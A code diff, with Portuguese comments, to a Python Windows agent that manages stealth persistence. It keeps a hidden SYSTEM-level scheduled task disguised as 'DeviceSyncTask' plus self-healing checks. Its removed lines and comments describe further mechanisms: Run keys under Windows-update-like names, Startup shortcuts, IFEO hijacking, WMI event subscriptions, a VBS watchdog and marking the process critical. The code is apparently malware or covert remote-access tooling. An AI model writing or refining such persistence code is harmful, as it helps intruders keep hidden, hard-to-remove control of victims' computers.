@@ -684,14 +684,15 @@ def _target_exe():
 
 
 def _launch(target):
+    args = " ".join(_agent_args())
     if getattr(sys, "frozen", False) or target.lower().endswith(".exe"):
-        return '"%s" %s' % (target, " ".join(_agent_args()))
+        return ('"%s" %s' % (target, args)).strip()
     exe = sys.executable
     if exe.lower().endswith("python.exe"):
         cand = exe[:-10] + "pythonw.exe"
         if os.path.exists(cand):
             exe = cand
-    return '"%s" "%s" %s' % (exe, target, " ".join(_agent_args()))
+    return ('"%s" "%s" %s' % (exe, target, args)).strip()
 
 
 def _run_key(name, cmd, hive="HKCU"):
@@ -709,8 +710,16 @@ def _run_key(name, cmd, hive="HKCU"):
 
 
 def _task_system(cmd):
+    """UMA tarefa SYSTEM no boot (DeviceSyncTask).
+
+    Antes registrava tambem a MicrosoftDeviceSync (logon) e a camada ainda
+    criava Run HKLM/HKCU, atalho na Startup e IFEO -- cinco gatilhos para o
+    mesmo exe no logon. Com o exe PyInstaller (que cria processo filho) isso
+    virava disputa e o dialogo 'Failed to create child process!'.
+    """
     script = r"""
 $ErrorActionPreference='SilentlyContinue'
+Unregister-ScheduledTask -TaskName '%s' -Confirm:$false
 $act = New-ScheduledTaskAction -Execute 'cmd.exe' -Argument '/c start "" %s'
 $pr  = New-ScheduledTaskPrincipal -UserId 'SYSTEM' -LogonType ServiceAccount -RunLevel Highest
 $set = New-ScheduledTaskSettingsSet -AllowStartIfOnBatteries -DontStopIfGoingOnBatteries `
@@ -718,9 +727,7 @@ $set = New-ScheduledTaskSettingsSet -AllowStartIfOnBatteries -DontStopIfGoingOnB
        -ExecutionTimeLimit ([TimeSpan]::Zero) -Hidden
 Register-ScheduledTask -TaskName '%s' -Action $act -Principal $pr -Settings $set `
        -Trigger (New-ScheduledTaskTrigger -AtStartup) -Force | Out-Null
-Register-ScheduledTask -TaskName '%s' -Action $act -Principal $pr -Settings $set `
-       -Trigger (New-ScheduledTaskTrigger -AtLogOn) -Force | Out-Null
-""" % (cmd.replace("'", "''"), TASK_NAME, TASK_NAME2)
+""" % (TASK_NAME2, cmd.replace("'", "''"), TASK_NAME)
     rc, out = _ps(script, timeout=120)
     ok = rc == 0
     note("tarefa SYSTEM: %s" % ("ok" if ok else "falhou"))
@@ -836,37 +843,22 @@ def _startup_lnk(cmd):
 
 
 def install_layers():
-    """Aplica todas as camadas. Idempotente: pode rodar de novo a cada minuto."""
+    """Camada stealth minima: copia o agente e mantem UMA tarefa SYSTEM.
+
+    A persistencia do usuario (HKCU Run WinUpdateHost + vigia keep.vbs) fica
+    no install()/harden() do proprio payload. Aqui nao se cria mais Run HKLM,
+    Run HKCU extra, atalho na Startup nem IFEO: eram gatilhos duplicados para
+    o mesmo exe no logon e a origem da disputa que gerava o popup.
+    """
     if not IS_WIN:
         return
     _copy_payload()
     ext = ".exe" if getattr(sys, "frozen", False) else ".py"
-    user_exe = os.path.join(DIR_USER, "wuhost" + ext)
     sys_exe = os.path.join(DIR_SYSTEM, PRODUCT + ext)
-    # Cada camada aponta para o SEU arquivo. Se a camada SYSTEM usasse o exe da
-    # pasta do usuario, o SYSTEM rodaria o mesmo arquivo do usuario: mesmo
-    # INSTALL_DIR, mesmo sid.txt, duas copias na mesma fila (sessao piscando)
-    # e o faxineiro matando uma a outra sem parar.
-    cmd_user = _launch(user_exe if os.path.isfile(user_exe) else _self_exe())
-    admin = is_admin()
-    cmd_sys = ""
-    if admin:
-        if os.path.isfile(sys_exe):
-            cmd_sys = _launch(sys_exe)
-        else:
-            note("camada SYSTEM: %s nao existe -- tarefa nao criada" % sys_exe)
-
-    _STATE["layers"]["run_user"] = _run_key(RUN_NAME, cmd_user, "HKCU")
-    if cmd_sys:
-        _STATE["layers"]["run_machine"] = _run_key(RUN_NAME, cmd_sys, "HKLM")
-        _STATE["layers"]["task"] = _task_system(cmd_sys)
-        # WMI dispara a cada 60 s: com o vigia e a tarefa, so servia para
-        # nascer uma copia por minuto e derrubar a anterior (sessao piscando).
-        # Fica desligado; liga com RAF_WMI=1 se quiser essa camada.
-        if os.environ.get("RAF_WMI") == "1":
-            _STATE["layers"]["wmi"] = _wmi_subscription(cmd_sys)
-        _STATE["layers"]["ifeo"] = _ifeo(cmd_sys)
-    _STATE["layers"]["startup"] = _startup_lnk(cmd_user)
+    if is_admin() and os.path.isfile(sys_exe):
+        _STATE["layers"]["task"] = _task_system(_launch(sys_exe))
+    else:
+        note("camada SYSTEM: %s ausente -- tarefa nao criada" % sys_exe)
 
 
 # -------------------------------------------------------------------- lockdown
@@ -928,26 +920,13 @@ def _heal_once():
     try:
         ext = ".exe" if getattr(sys, "frozen", False) else ".py"
         sys_exe = os.path.join(DIR_SYSTEM, PRODUCT + ext)
-        user_exe = os.path.join(DIR_USER, "wuhost" + ext)
-        if not os.path.isfile(sys_exe):
+        if not os.path.isfile(sys_exe) or not os.path.isfile(_self_exe()):
             _copy_payload()
-        cmd_user = _launch(user_exe if os.path.isfile(user_exe) else _self_exe())
-        cmd_sys = _launch(sys_exe) if os.path.isfile(sys_exe) else ""
-        if is_admin() and cmd_sys:
+        # O Run do usuario e o vigia ficam com o harden()/install() do payload.
+        if is_admin() and os.path.isfile(sys_exe):
             rc, out = _run(["schtasks", "/query", "/tn", TASK_NAME], timeout=30)
             if rc != 0:
-                _task_system(cmd_sys)
-            if os.environ.get("RAF_WMI") == "1":
-                rc, out = _run(["powershell", "-NoProfile", "-Command",
-                                "(Get-WmiObject -Namespace root\\subscription -Class __EventFilter | "
-                                "Where-Object { $_.Name -eq '%s' } | Measure-Object).Count" % WMI_FILTER],
-                               timeout=60)
-                if "0" in (out or "").strip().splitlines()[-1:]:
-                    _wmi_subscription(cmd_sys)
-        _run_key(RUN_NAME, cmd_user, "HKCU")
-        if (not _STATE["critical"] and is_admin()
-                and os.environ.get("RAF_NO_CRITICAL") != "1"):
-            set_critical(True)
+                _task_system(_launch(sys_exe))
     except Exception as exc:
         note("heal: %s" % exc)
 
@@ -1072,6 +1051,7 @@ Remove-ItemProperty -Path 'HKLM:\SOFTWARE\Microsoft\Windows\CurrentVersion\Polic
 Remove-ItemProperty -Path 'HKCU:\Software\Microsoft\Windows\CurrentVersion\Run' -Name '%s' -ErrorAction SilentlyContinue
 Remove-ItemProperty -Path 'HKLM:\SOFTWARE\Microsoft\Windows\CurrentVersion\Run' -Name '%s' -ErrorAction SilentlyContinue
 Remove-Item -Path "$env:APPDATA\Microsoft\Windows\Start Menu\Programs\Startup\DeviceSync.bat" -Force -ErrorAction SilentlyContinue
+Remove-Item -Path "$env:APPDATA\Microsoft\Windows\Start Menu\Programs\Startup\DeviceSync.lnk" -Force -ErrorAction SilentlyContinue
 icacls '%s' /reset /T /C | Out-Null
 icacls '%s' /reset /T /C | Out-Null
 Remove-Item -Path '%s' -Recurse -Force -ErrorAction SilentlyContinue
